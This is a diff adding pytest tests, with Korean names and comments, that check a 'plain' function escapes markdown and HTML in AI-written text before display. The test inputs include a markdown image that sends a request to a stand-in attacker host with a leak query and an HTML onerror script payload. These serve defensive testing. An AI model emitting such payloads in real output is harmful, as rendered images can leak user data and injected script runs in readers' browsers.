@@ -231,3 +231,36 @@ def test_보고서에_설명을_쓴_AI와_판정에_AI를_쓰지_않았음을_�
     ex = Explanation(answer="가", detail="", limitations=[], numbers=[], source="llm", llm_calls=[call])
     assert explain_source_text(ex) == msg.EXPLAIN_BY_AI.format(model="Claude Haiku 5.5")
     assert explain_source_text(None) == msg.EXPLAIN_BY_TEMPLATE
+
+
+@pytest.mark.parametrize(
+    "attack",
+    [
+        "![x](http://evil.example/leak?q=1)",  # 이미지: 화면을 여는 순간 외부 주소로 요청
+        "[여기를 누르세요](http://evil.example)",
+        "<img src=x onerror=alert(1)>",
+        "# 큰 제목으로 화면 덮기",
+        "| 표 | 만들기 |\n|---|---|",
+        "`코드`와 **굵게**, ~~취소선~~",
+        "1. 목록\n- 목록",
+    ],
+)
+def test_AI_문장은_마크다운으로_그려지지_않게_글자_그대로_낸다(attack):
+    """설명 카드·되묻기 질문·선택지·Agent 기록에 쓰는 msg.plain (2026-11-06 LLM 출구 막기)."""
+    import re
+
+    from oreum.report import messages as msg
+
+    out = msg.plain(attack)
+    # 마크다운·HTML로 읽힐 기호는 모두 \ 뒤에 있음 → 글자로만 보임
+    assert not re.search(r"(?<!\\)[`*_\[\]()#!|<>~]", out)
+    assert re.sub(r"\\(.)", r"\1", out).replace("  \n", "\n") == attack  # 글자는 그대로
+
+
+def test_AI_문장이_나가는_화면은_모두_plain을_거친다():
+    from oreum.config import ROOT
+
+    ask = (ROOT / "app" / "views" / "ask.py").read_text(encoding="utf-8")
+    result = (ROOT / "app" / "views" / "result.py").read_text(encoding="utf-8")
+    assert "msg.plain(loop.ask.question)" in ask and "msg.plain(opt)" in ask and "msg.plain(line)" in ask
+    assert "msg.plain(ex.answer)" in result and "msg.plain(ex.detail)" in result
